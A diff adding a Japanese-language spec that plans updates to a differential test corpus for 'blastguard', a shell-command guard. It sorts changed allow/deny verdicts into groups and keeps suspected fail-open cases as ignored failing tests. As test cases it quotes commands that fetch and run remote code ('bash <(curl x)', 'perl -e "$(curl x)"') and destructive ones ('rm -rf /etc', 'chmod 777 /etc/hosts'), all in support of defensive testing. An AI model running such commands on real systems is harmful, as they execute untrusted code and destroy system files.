@@ -1,0 +1,133 @@
+[spec]
+id = "e55ff40d-corpus-reanchor"
+title = "blastguard shell_parser_differential_corpus の古い期待値を現行裁定へ再アンカーし、fail-open の疑いは RED のまま残す"
+status = "draft"
+provenance_commit = "5f8d005e1"
+date = "2026-12-24"
+canon = []
+
+# 起点 5f8d005e1 の観測: `cargo test -p blastguard --test shell_parser_differential_corpus_20261115` は
+# 59 passed; 18 failed。内訳は control 17 件と sanity_allow_twins_of_fp_targets_are_allowed_here 1 件
+# (中の check_control 4 件 sanity_1755_cmdsubst_heredoc / sanity_1752_quoted_heredoc_cmdsubst /
+# sanity_1791_twin_fd / sanity_perl_pi_e が期待 deny・実測 allow)。
+#
+# 分類(観測):
+#  G1 制限側へ変わっただけ(期待 (ask,deny) → 実測 (deny,deny)): control_1771_python_c_os_system_append_runtime_path,
+#     control_1777_commit_editmsg_run_protected_write, control_1793_backtick_command_word,
+#     control_1793_quoted_heredoc_fed_to_sh_backtick_rm, control_1795_unquoted_heredoc_backtick_var_to_json,
+#     control_bash_c_curl_substitution。
+#  G2 中身が決まっていて無害な形が allow に変わった(古い期待値): control_1755_commit_m_double_quoted_backtick,
+#     control_1739_unquoted_commit_heredoc_multiline_backtick, control_1752_unquoted_heredoc_function_substitution,
+#     control_1778_python_stdin_rmtree_call, control_1778_python_stdin_rmtree_after_triple_literal,
+#     control_1778_python_stdin_exec_rmtree_literal, control_1793_unquoted_commit_heredoc_backtick_var,
+#     sanity_1755_cmdsubst_heredoc, sanity_1752_quoted_heredoc_cmdsubst, sanity_perl_pi_e。
+#  G3 シェル / インタプリタが読むプログラムが決まらない形が allow に変わった(fail-open の疑い。
+#     blastguard-policy.md §0 (b)「何を実行するか決まらないもの: `eval`、コマンド語が変数や `$(…)`、`… | bash` など
+#     シェル・インタプリタへの流し込み」): control_1732_perl_double_quoted_home, control_1761_perl_double_quoted_cmdsub,
+#     control_1781_bash_dup_fd3, control_1791_dup_target_real_expansion, sanity_1791_twin_fd。
+
+[[requirement]]
+id = "R1"
+statement = "differential corpus のテストファイルが exit 0 で終わる(RED→GREEN)。"
+acceptance = [
+    "`cargo test -p blastguard --test shell_parser_differential_corpus_20261115` が exit 0 で終わり、failed が 0 である",
+    "ignored はちょうど 29 件(起点の 24 件 + G3 の 5 件)で、増えた 5 件の名前は G3 に一致する",
+]
+assumptions = ["A1", "A2", "A3"]
+falsifiable = true
+
+[[requirement]]
+id = "R2"
+statement = "G1 の control は control! のまま、観測される新しい (main, subagent) の組を assert する。"
+acceptance = [
+    "G1 の各テストはコマンド文字列が変わらず、期待値の組は両方とも deny または ask で、起点より緩くない",
+    "G1 の 6 件を --exact で実行して 6 passed",
+]
+assumptions = ["A1"]
+falsifiable = true
+
+[[requirement]]
+id = "R3"
+statement = "G2 の形は、テスト名を変えずに main / subagent の両モードで allow を assert する。"
+acceptance = [
+    "G2 の control は control! から同名の明示 `#[test] fn` に置き換わり、コマンド文字列は元のまま、両モードで allow を assert する",
+    "G2 の sanity の 3 コマンドは削除されず、元の文字列のまま両モードで allow を assert する",
+    "各テストのコメントに、裁定 2026-12-08 の逐語「blastguardのミッションはシステムを破壊しない、repoはmainを破壊しないことで、他は許可するし、他のことはしない。」がある",
+    "allow に緩めた全テスト名と根拠の裁定が commit message に列挙されている",
+    "G2 の control 7 件と sanity_allow_twins_of_fp_targets_are_allowed_here を --exact で実行して 8 passed",
+]
+assumptions = ["A1", "A2"]
+falsifiable = true
+
+[[requirement]]
+id = "R4"
+statement = "G3 の形は allow に再アンカーせず、起点の制限側の期待値のまま、fail-open の疑いの RED として ignore し、backlog に記録する。"
+acceptance = [
+    "G3 の各コマンドの期待値は起点と同じ(control は (ask, deny)、sanity_1791_twin_fd は (deny, deny))",
+    "G3 の各テストは `#[ignore = \"RED: ...\"]` を持ち、理由に blastguard-policy.md §0 (b) の疑いであることが書かれている。sanity_1791_twin_fd は単独の test fn に分ける",
+    "`cargo test -p blastguard --test shell_parser_differential_corpus_20261115 -- --ignored --exact <G3 の 5 名>` の出力に `0 passed; 5 failed` がある(疑いが実装上まだ残っていることの観測。起点では 0 件実行で RED)",
+    "G3 を名指す backlog タスクが存在し、`bash <(curl x)`・`exec 3< <(curl x); bash <&3`・`perl -e \"$(curl x)\"` も含む。A3 の判断待ちが fde pending に載っている",
+    "報告では G3 の 5 件を未解決・ignore 中と書き、pass に数えない",
+]
+assumptions = ["A3"]
+falsifiable = true
+
+[[requirement]]
+id = "R5"
+statement = "(回帰ガード) G2 の各形に、形を保った破壊の双子の control があり、deny を assert する。"
+kind = "guard"
+acceptance = [
+    "G2 の各形について、展開の位置・引用の種類・heredoc の種類を保ったまま中身を system パスの破壊(rm -rf /etc・chmod 777 /etc/hosts 等)に替えた control が 1 つ以上あり、期待値が (deny, deny) である。quoted heredoc の中身がデータになる形(sanity_1752 / sanity_1755)は、実行される側の双子にする(unquoted `cat <<EOF` に `$(rm -rf /etc)`、`$( … )` 内の heredoc の後に `rm -rf /etc`)。sanity_perl_pi_e の双子は対象を /etc/hosts にする",
+    "heredoc 内のバッククォートの形と python stdin の形には、main の破壊(main checkout の `.git` の rmtree 等)の双子が少なくとも 1 つずつある。観測で deny にならない双子は足さず、backlog に記録する",
+    "各テストと双子の対応がコメントから追える",
+    "双子の control がすべて pass する",
+]
+assumptions = ["A1"]
+falsifiable = true
+
+[[requirement]]
+id = "R6"
+statement = "(回帰ガード) blastguard の実装は変えず、18 件以外の既存テストの期待値も変えない。version は lockstep で上げる。"
+kind = "guard"
+acceptance = [
+    "`git diff 5f8d005e1 -- crates/blastguard/src crates/blastguard/rules` が空である",
+    "起点で pass していた control / sanity / fp_target のコマンド文字列と期待値が変わっていない",
+    "blastguard の version が Cargo.toml・plugin.json・marketplace.json で同じ値に patch 以上上がっている",
+]
+assumptions = []
+falsifiable = true
+
+[[assumption]]
+id = "A1"
+statement = "pre-commit の check-test-weakening を変えも迂回もしない。テスト名は変えない。変更は 3 段の別コミットにする: M1 = ignore 付きの sanity_1791_twin_fd fn を追加(一時的に重複。理由行 ignore-added)、M2 = sanity の 3 件を allow にし元の 1791 の行を削除(assertion-removed)、M3 = control の変換と双子の追加(ignore-added)。ゲートが累積差分で Undetermined になるなら、各段を main に統合してから次へ進む。"
+basis = "検証者の実測(使い捨て repo): M1/M2/M3 の 3 段はいずれも理由行つきで exit 0。1791 の分離を sanity の修正と同じコミットにすると exit 2。control_ を allow_ に改名すると exit 2。"
+reversible = true
+blocking = false
+
+[[assumption]]
+id = "A2"
+statement = "G2 の allow は裁定 2026-12-08 の使命フィルタどおりの古い期待値の更新である。中身が決まっていて、同じ形に破壊的な中身を入れると deny になることを観測している。"
+basis = "観測: `git commit -m \"x `rm -rf /etc`\"`・heredoc 内の `chmod 777 /etc/hosts`・python stdin の rmtree(\"/etc\") はいずれも deny。"
+reversible = true
+blocking = false
+
+[[assumption]]
+id = "A3"
+statement = "G3 を allow にするか、実装を直して deny にするかは人間の判断(fde pending)。それまでは安全側として制限側の期待値を RED として残す。"
+basis = "blastguard-policy.md §0 (b) は流し込みを「おそれ」に数え、同文書の後段は「判定不能も Allow」と書く。どちらで読むかは文書から決まらない。"
+reversible = true
+blocking = false
+
+[[assumption]]
+id = "A4"
+statement = "R5・R6 は回帰ガードとして PASS で完了にする。R1〜R4 は RED→GREEN。"
+basis = "双子と非変更の条件は起点で RED にならない。spec で回帰ガードと宣言した要件だけ PASS で完了する裁定(2026-12-14)。"
+reversible = true
+blocking = false
+
+[[assumption]]
+id = "A5"
+statement = "type: harness"
+basis = "対象は harness リポジトリの blastguard のテストで、アプリではない。"
+reversible = true
+blocking = false
